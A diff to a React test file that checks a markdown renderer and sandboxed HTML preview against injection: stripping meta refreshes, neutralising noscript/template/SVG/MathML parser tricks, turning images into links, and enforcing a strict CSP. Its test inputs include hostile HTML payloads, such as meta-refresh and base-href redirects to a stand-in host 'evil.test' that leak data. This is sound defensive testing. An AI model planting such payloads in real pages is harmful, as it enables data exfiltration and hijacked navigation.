@@ -1,8 +1,27 @@
 import { render, screen } from "@testing-library/react";
 import userEvent from "@testing-library/user-event";
 import { describe, expect, it, vi } from "vitest";
+import indexHtml from "../../index.html?raw";
 import { SafeMarkdown, sanitizeMarkdownUrl } from "./SafeMarkdown";
 import { buildSandboxedHtmlSrcDoc } from "./SandboxedHtmlPreview";
+
+/** The sources of each directive in the one CSP of an HTML document. */
+function readCsp(html: string): Record<string, string[]> {
+  const policies = Array.from(
+    new DOMParser()
+      .parseFromString(html, "text/html")
+      .querySelectorAll('meta[http-equiv="Content-Security-Policy" i]'),
+  );
+  expect(policies).toHaveLength(1);
+  return Object.fromEntries(
+    policies[0]!
+      .getAttribute("content")!
+      .split(";")
+      .map((directive) => directive.trim().split(/\s+/))
+      .filter(([name]) => name)
+      .map(([name, ...sources]) => [name!.toLowerCase(), sources]),
+  );
+}
 
 describe("SafeMarkdown", () => {
   it("renders headings, inline formatting, lists, blockquotes, and valid http(s) links safely", () => {
@@ -226,9 +245,19 @@ describe("SafeMarkdown", () => {
     expect(iframe.getAttribute("referrerpolicy")).toBe("no-referrer");
 
     const srcDoc = iframe.getAttribute("srcdoc") ?? "";
-    expect(srcDoc).toContain(
-      "default-src 'none'; style-src 'unsafe-inline'; script-src 'unsafe-inline'; img-src data: https:; font-src data:;",
-    );
+    const csp = readCsp(srcDoc);
+    expect(csp).toMatchObject({
+      "default-src": ["'none'"],
+      "script-src": ["'unsafe-inline'"],
+      "style-src": ["'unsafe-inline'"],
+      "base-uri": ["'none'"],
+      "form-action": ["'none'"],
+    });
+    // Whatever else it allows has to be part of the document already.
+    const localSources = ["'none'", "'unsafe-inline'", "data:", "blob:"];
+    for (const source of Object.values(csp).flat()) {
+      expect(localSources).toContain(source);
+    }
     expect(srcDoc).toContain("--background:");
     expect(srcDoc).toContain("--chart-1:");
 
@@ -308,5 +337,132 @@ describe("SafeMarkdown", () => {
     expect(srcDoc).toContain("<p>Price: $&amp;</p>");
     // Height measurement script must measure body only (never docEl.scrollHeight) so visuals can shrink.
     expect(srcDoc).not.toContain("docEl.scrollHeight");
+  });
+
+  it("strips every http-equiv meta an HTML preview brings along", () => {
+    const srcDoc = buildSandboxedHtmlSrcDoc(
+      [
+        '<meta http-equiv="refresh" content="0;url=https://evil.test/?leak">',
+        '<meta name="author" content="An agent">',
+        '<p>Report</p><div><META HTTP-EQUIV=" Refresh " content="5"></div>',
+        '<meta http-equiv="x-dns-prefetch-control" content="on">',
+      ].join(""),
+      "sbx_sec_2",
+      {},
+    );
+
+    const parsed = new DOMParser().parseFromString(srcDoc, "text/html");
+    expect(
+      Array.from(parsed.querySelectorAll("meta[http-equiv]"), (meta) =>
+        meta.getAttribute("http-equiv"),
+      ),
+    ).toEqual(["Content-Security-Policy"]);
+    expect(srcDoc).not.toContain("evil.test");
+    expect(parsed.querySelector('meta[name="author"]')).not.toBeNull();
+    expect(parsed.querySelector("p")?.textContent).toBe("Report");
+  });
+
+  it.each([
+    [
+      "a noscript",
+      '<body><noscript><p title="</noscript><meta http-equiv=refresh content=0;url=https://evil.test>">x</p></noscript>',
+    ],
+    [
+      "a noscript in the head",
+      '<head><noscript><style title="</noscript><base href=https://evil.test>"></style></noscript></head>',
+    ],
+    [
+      "a noscript in a template",
+      '<template><noscript><p title="</noscript></template><meta http-equiv=refresh content=0;url=https://evil.test>"></p></noscript></template>',
+    ],
+    [
+      "nested templates",
+      '<template shadowrootmode="open"><template><base href="https://evil.test"></template></template>',
+    ],
+    [
+      "an SVG template",
+      '<svg><template><base href="https://evil.test"></base></template></svg>',
+    ],
+    [
+      "a MathML template",
+      '<math><template><base href="https://evil.test"></base></template></math>',
+    ],
+  ])("leaves no markup hidden in %s for the preview to find", (_where, hidden) => {
+    const srcDoc = buildSandboxedHtmlSrcDoc(
+      `${hidden}<p>Report</p>`,
+      "sbx_sec_3",
+      {},
+    );
+
+    // Neither as markup nor as text that another parser could take for markup.
+    expect(srcDoc).not.toContain("evil.test");
+    expect(srcDoc).not.toMatch(/<\/?noscript/i);
+    expect(srcDoc).toContain("<p>Report</p>");
+  });
+
+  it("links to images instead of loading them", () => {
+    const { container } = render(
+      <SafeMarkdown
+        content={[
+          "![Build chart](https://img.example.org/c.png?d=secret)",
+          "![](http://cdn.example.net:8080/pixel.gif)",
+          `![Own origin](${window.location.origin}/api/v1/auth/me)`,
+          "![By reference][chart]",
+          "",
+          "[chart]: https://ref.example.org/r.png",
+        ].join("\n")}
+      />,
+    );
+
+    expect(
+      container.querySelectorAll("img, picture, source, object, embed"),
+    ).toHaveLength(0);
+    expect(container.innerHTML).not.toMatch(/\ssrc(set)?=|url\(/i);
+    const link = screen.getByRole("link", {
+      name: "Build chart (img.example.org)",
+    });
+    expect(link).toHaveAttribute(
+      "href",
+      "https://img.example.org/c.png?d=secret",
+    );
+    expect(link).toHaveAttribute("rel", "noopener noreferrer");
+    expect(link).toHaveAttribute("target", "_blank");
+    for (const name of [
+      "Image (cdn.example.net:8080)",
+      `Own origin (${window.location.host})`,
+      "By reference (ref.example.org)",
+    ]) {
+      expect(screen.getByRole("link", { name })).toBeInTheDocument();
+    }
+  });
+
+  it("names a linked image without nesting links or naming another host", () => {
+    const consoleError = vi.spyOn(console, "error");
+    render(
+      <SafeMarkdown content="[![Build status](https://img.example.org/b.svg)](https://ci.example.org/runs)" />,
+    );
+
+    const link = screen.getByRole("link", { name: "Build status" });
+    expect(link).toHaveAttribute("href", "https://ci.example.org/runs");
+    expect(link).not.toHaveTextContent("img.example.org");
+    expect(screen.getAllByRole("link")).toHaveLength(1);
+    // React reports links inside links.
+    expect(consoleError).not.toHaveBeenCalled();
+    consoleError.mockRestore();
+  });
+});
+
+describe("app content security policy", () => {
+  it("keeps previews in place and remote content out", () => {
+    const csp = readCsp(indexHtml);
+    expect(csp).toMatchObject({
+      "default-src": ["'self'"],
+      // Governs navigation too: a preview could otherwise carry data out in a URL.
+      "frame-src": ["'none'"],
+      "object-src": ["'none'"],
+      "base-uri": ["'none'"],
+      "img-src": ["'self'", "data:", "blob:"],
+    });
+    expect(csp["script-src"]).toEqual(["'self'", "'unsafe-inline'"]);
   });
 });
